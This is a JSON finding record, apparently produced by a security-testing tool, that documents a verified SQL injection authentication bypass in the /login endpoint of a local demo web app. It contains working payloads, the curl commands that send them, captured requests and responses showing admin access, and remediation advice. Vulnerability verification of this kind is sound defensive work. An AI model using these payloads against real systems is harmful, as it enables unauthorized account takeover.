@@ -1,0 +1,121 @@
+{
+	"id": "fnd_01a31a77",
+	"title": "SQL injection / authentication bypass in /login",
+	"severity": "high",
+	"cvss": 8.1,
+	"cwe": "CWE-89",
+	"owasp": "A03:2021",
+	"vuln_class": "sqli",
+	"asset_ids": [
+		"ast_edcd9309",
+		"ast_e358b1b6"
+	],
+	"endpoint": "http://127.0.0.1:18080/login",
+	"parameter": "username",
+	"status": "verified",
+	"confidence": "observed",
+	"proof_basis": "executed_live",
+	"preconditions": "Live in-scope target http://127.0.0.1:18080 must be reachable. Reproduction uses only benign authentication-bypass payloads (no destructive SQL). TARGET env var may override the base URL.",
+	"evidence": [
+		{
+			"id": "ev_217ad08f",
+			"kind": "command_output",
+			"title": "Auth bypass payload username=admin' OR '1'='1'-- (full request/response trace)",
+			"command": "curl -sS --trace-ascii ./evidence/login_sqli_or_true.txt --data-urlencode \"username=admin' OR '1'='1'--\" --data-urlencode \"password=anything\" http://127.0.0.1:18080/login",
+			"artifact": "./.exocomp/evidence/fnd_01a31a77/ev_217ad08f-login_sqli_or_true.txt",
+			"sha256": "7229017cadf8ed3d4852e1ed1abeee845a864761af21a3266382132d250cc8ff",
+			"size": 1422,
+			"created_at": "2026-12-14 12:19:19"
+		},
+		{
+			"id": "ev_94124dfd",
+			"kind": "command_output",
+			"title": "Auth bypass payload username=admin'-- (full request/response trace)",
+			"command": "curl -sS --trace-ascii ./evidence/login_sqli_comment.txt --data-urlencode \"username=admin'--\" --data-urlencode \"password=anything\" http://127.0.0.1:18080/login",
+			"artifact": "./.exocomp/evidence/fnd_01a31a77/ev_94124dfd-login_sqli_comment.txt",
+			"sha256": "dcb8a4d17db7aa9a060ef846ee57adf31fd4a810e9b45ab4ad6ddacc8768ceb9",
+			"size": 1401,
+			"created_at": "2026-12-14 12:19:19"
+		},
+		{
+			"id": "ev_600a253a",
+			"kind": "unit_test",
+			"title": "Go unit test reproducing SQL injection / auth bypass in POST /login",
+			"artifact": "./.exocomp/evidence/fnd_01a31a77/ev_600a253a-sqli_test.go",
+			"sha256": "6e751b649058a40c0be11e284bd3fa6b61c353028e65fe479296b376eb58f5e6",
+			"size": 1611,
+			"created_at": "2026-12-14 12:23:10"
+		},
+		{
+			"id": "ev_9acaa801",
+			"kind": "test_run",
+			"title": "go test -v ./poc/ (SQLi auth bypass) — PASS",
+			"command": "go test -v ./poc/",
+			"exit_code": 0,
+			"environment": {
+				"TARGET": "http://127.0.0.1:18080",
+				"container": "none",
+				"runner": "go test via bundled go (host sandbox loopback)"
+			},
+			"content": "$ go test -v ./poc/\n=== RUN   TestSQLInjectionLoginBypass\n    sqli_test.go:48: sqli auth bypass confirmed: orTrue=\"...\u003cp\u003eWelcome, admin (admin).\u003c/p\u003e...\" comment=\"...\u003cp\u003eWelcome, admin (admin).\u003c/p\u003e...\"\n--- PASS: TestSQLInjectionLoginBypass (0.00s)\nPASS\nok  \tpocverify/poc\t0.014s",
+			"artifact": "./.exocomp/evidence/fnd_01a31a77/ev_9acaa801-evidence.txt",
+			"sha256": "0963d7d3bc71ce8b988941f7af4815cc091e837c12ccf7065762102738187e9b",
+			"size": 276,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 12:23:10"
+		},
+		{
+			"id": "ev_b49d0f4d",
+			"kind": "http_request",
+			"title": "Auth bypass request username=admin' OR '1'='1'--",
+			"content": "POST /login HTTP/1.1\nHost: 127.0.0.1:18080\nUser-Agent: Go-http-client/1.1\nContent-Length: 58\nContent-Type: application/x-www-form-urlencoded\nAccept-Encoding: gzip\n\npassword=anything\u0026username=admin%27+OR+%271%27%3D%271%27--",
+			"artifact": "./.exocomp/evidence/fnd_01a31a77/ev_b49d0f4d-evidence.txt",
+			"sha256": "e7274545feefaa9752585045b2f74bda6f7a1576e373392bd023193367721fb6",
+			"size": 222,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 12:23:10"
+		},
+		{
+			"id": "ev_0cd6a94c",
+			"kind": "http_response",
+			"title": "Auth bypass response (Welcome, admin)",
+			"content": "HTTP/1.0 200 OK\nContent-Length: 398\nContent-Type: text/plain; charset=utf-8\nDate: Mon, 14 Dec 2026 11:22:26 GMT\nServer: exocomp-demo-webapp/1.0 Python/3.12.13\n\n\u003c!doctype html\u003e\n\u003chtml lang=\"en\"\u003e\n\u003chead\u003e\n  \u003cmeta charset=\"utf-8\"\u003e\n  \u003ctitle\u003eLogin\u003c/title\u003e\n  \u003cstyle\u003e\n    body { font-family: sans-serif; max-width: 54rem; margin: 2rem auto; line-height: 1.5; }\n    input, textarea, button { display: block; margin: 0.35rem 0; }\n    textarea, input { width: 100%; }\n    li { margin: 0.35rem 0; }\n  \u003c/style\u003e\n\u003c/head\u003e\n\u003cbody\u003e\n\u003cp\u003eWelcome, admin (admin).\u003c/p\u003e\n\u003c/body\u003e\n\u003c/html\u003e",
+			"artifact": "./.exocomp/evidence/fnd_01a31a77/ev_0cd6a94c-evidence.txt",
+			"sha256": "d834355f444922aad9b4695d3e732931a578ed86220852f8757cf7f649a26c39",
+			"size": 557,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 12:23:10"
+		},
+		{
+			"id": "ev_12b4241e",
+			"kind": "http_request",
+			"title": "Auth bypass request username=admin'--",
+			"content": "POST /login HTTP/1.1\nHost: 127.0.0.1:18080\nUser-Agent: Go-http-client/1.1\nContent-Length: 37\nContent-Type: application/x-www-form-urlencoded\nAccept-Encoding: gzip\n\npassword=anything\u0026username=admin%27--",
+			"artifact": "./.exocomp/evidence/fnd_01a31a77/ev_12b4241e-evidence.txt",
+			"sha256": "64ec5f30305c077bb8cfe8d3f8571b4ec8a7a258f2816e22c11daa2c56dbfc5c",
+			"size": 201,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 12:23:10"
+		},
+		{
+			"id": "ev_ee51ce58",
+			"kind": "http_response",
+			"title": "Auth bypass response (Welcome, admin) via comment payload",
+			"content": "HTTP/1.0 200 OK\nContent-Length: 398\nContent-Type: text/plain; charset=utf-8\nDate: Mon, 14 Dec 2026 11:22:26 GMT\nServer: exocomp-demo-webapp/1.0 Python/3.12.13\n\n\u003c!doctype html\u003e\n\u003chtml lang=\"en\"\u003e\n\u003chead\u003e\n  \u003cmeta charset=\"utf-8\"\u003e\n  \u003ctitle\u003eLogin\u003c/title\u003e\n  \u003cstyle\u003e\n    body { font-family: sans-serif; max-width: 54rem; margin: 2rem auto; line-height: 1.5; }\n    input, textarea, button { display: block; margin: 0.35rem 0; }\n    textarea, input { width: 100%; }\n    li { margin: 0.35rem 0; }\n  \u003c/style\u003e\n\u003c/head\u003e\n\u003cbody\u003e\n\u003cp\u003eWelcome, admin (admin).\u003c/p\u003e\n\u003c/body\u003e\n\u003c/html\u003e",
+			"artifact": "./.exocomp/evidence/fnd_01a31a77/ev_ee51ce58-evidence.txt",
+			"sha256": "d834355f444922aad9b4695d3e732931a578ed86220852f8757cf7f649a26c39",
+			"size": 557,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 12:23:10"
+		}
+	],
+	"reproduction": "1. Baseline: POST /login username=admin\u0026password=[REDACTED] -\u003e HTTP 200, \"Welcome, admin (admin).\"\n2. Baseline: POST /login username=foo\u0026password=[REDACTED] -\u003e HTTP 200, \"Invalid credentials.\"\n3. Payload: POST /login username=admin' OR '1'='1'--\u0026password=[REDACTED] -\u003e HTTP 200, \"Welcome, admin (admin).\" (auth bypass)\n4. Payload: POST /login username=admin'--\u0026password=[REDACTED] -\u003e HTTP 200, \"Welcome, admin (admin).\" (auth bypass)\nThe two payloads both authenticate as admin with an arbitrary/incorrect password, proving SQL injection in the login query.",
+	"impact": "The /login endpoint concatenates the username and password parameters directly into a SQL query without parameterization. An attacker can submit crafted credentials to bypass authentication and log in as an arbitrary user (demonstrated as admin) without knowing the password. Depending on the query structure this could also allow data exfiltration or modification via stacked/UNION injection.",
+	"remediation": "Use parameterized/prepared statements with bound parameters for all database queries. Never concatenate user input into SQL. Additionally enforce least-privilege database accounts and hash passwords with a strong KDF.",
+	"counterevidence": "",
+	"source_scan_id": "sqli-login-reconfirm",
+	"created_at": "2026-12-14 12:19:13",
+	"updated_at": "2026-12-14 12:23:15",
+	"verified_at": "2026-12-14 12:23:15",
+	"verified_by": "Lenka Proofelli"
+}
